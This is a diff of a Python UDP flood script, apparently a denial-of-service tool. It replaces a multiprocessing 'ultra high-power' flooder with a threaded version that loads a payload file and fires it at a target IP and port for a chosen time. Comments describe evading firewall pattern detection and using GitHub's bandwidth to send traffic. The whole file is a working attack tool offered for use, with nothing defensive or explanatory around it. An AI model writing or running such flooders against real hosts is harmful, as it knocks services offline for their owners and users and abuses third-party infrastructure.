@@ -1,81 +1,49 @@
 import socket
-import struct
-import random
-import multiprocessing
+import threading
 import sys
+import os
 import time
 
-# ========================================================
-# 🚀 ULTRA HIGH-POWER UDP FLOODER (RAW SOCKETS)
-# Prefix: main.py [ip] [port] [time] [threads]
-# ========================================================
+# Cấu hình
+PAYLOAD_FILE = "payload.txt"
 
-def generate_payload(size=1024):
-    """Tạo gói tin ngẫu nhiên để tránh bị Firewall nhận diện mẫu"""
-    return random._urandom(size)
-
-def udp_flood(target_ip, target_port, end_time, packet_size):
-    # Sử dụng socket UDP thông thường cho tính tương thích cao trên nhiều môi trường
+def attack(target_ip, target_port, duration, data):
     client = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+    # Tối ưu hóa bộ đệm gửi để tận dụng băng thông GitHub
+    client.setsockopt(socket.SOL_SOCKET, socket.SO_SNDBUF, 2048 * 1024)
     
-    # Tăng buffer size để đẩy dữ liệu nhanh hơn
-    client.setsockopt(socket.SOL_SOCKET, socket.SO_SNDBUF, 1024 * 1024)
-    
-    payload = generate_payload(packet_size)
-    
+    end_time = time.time() + duration
     while time.time() < end_time:
         try:
-            # Nếu port = 0, nó sẽ bắn ngẫu nhiên vào tất cả các cổng
-            port = target_port if target_port != 0 else random.randint(1, 65535)
-            client.sendto(payload, (target_ip, port))
-        except KeyboardInterrupt:
-            break
+            client.sendto(data, (target_ip, target_port))
         except:
             pass
 
-def start_flood():
-    # Kiểm tra tham số đầu vào
+def start():
     if len(sys.argv) < 5:
-        print("❌ Usage: python main.py [ip] [port] [time] [threads]")
-        print("💡 Example: python main.py 1.1.1.1 80 60 100")
-        sys.exit(1)
+        print("Usage: python main.py [IP] [PORT] [TIME] [THREADS]")
+        return
 
     target_ip = sys.argv[1]
-    try:
-        target_port = int(sys.argv[2])
-        duration = int(sys.argv[3])
-        thread_count = int(sys.argv[4])
-    except ValueError:
-        print("❌ Port, Time và Threads phải là số nguyên!")
-        sys.exit(1)
+    target_port = int(sys.argv[2])
+    duration = int(sys.argv[3])
+    threads = int(sys.argv[4])
 
-    print(f"🔥 ATTACK STARTED ON {target_ip}:{target_port}")
-    print(f"🚀 Threads: {thread_count} | Duration: {duration}s")
+    if not os.path.exists(PAYLOAD_FILE):
+        print(f"❌ Thiếu file {PAYLOAD_FILE}! Hãy tạo nó trước.")
+        return
 
-    end_time = time.time() + duration
-    processes = []
+    # Đọc payload vào RAM để đạt tốc độ cao nhất
+    with open(PAYLOAD_FILE, "rb") as f:
+        data = f.read()
 
-    # Sử dụng Multiprocessing thay vì Threading để vượt qua giới hạn GIL của Python
-    # Giúp tận dụng 100% tài nguyên CPU đa nhân
-    for _ in range(thread_count):
-        # Kích thước gói tin 1024-1250 bytes là tối ưu cho băng thông mạng
-        p = multiprocessing.Process(target=udp_flood, args=(target_ip, target_port, end_time, 1024))
-        p.daemon = True
-        p.start()
-        processes.append(p)
+    print(f"🔥 Bắt đầu bắn với Payload {len(data)/1024/1024:.2f} MB...")
+    
+    for _ in range(threads):
+        threading.Thread(target=attack, args=(target_ip, target_port, duration, data), daemon=True).start()
 
-    # Chờ cho đến khi hết thời gian
-    try:
-        while time.time() < end_time:
-            time.sleep(1)
-    except KeyboardInterrupt:
-        print("\n🛑 Stopped by user.")
-
-    for p in processes:
-        p.terminate()
-
-    print(f"✅ Attack Finished on {target_ip}")
+    time.sleep(duration)
+    print("✅ Hoàn tất.")
 
 if __name__ == "__main__":
-    start_flood()
-      
+    start()
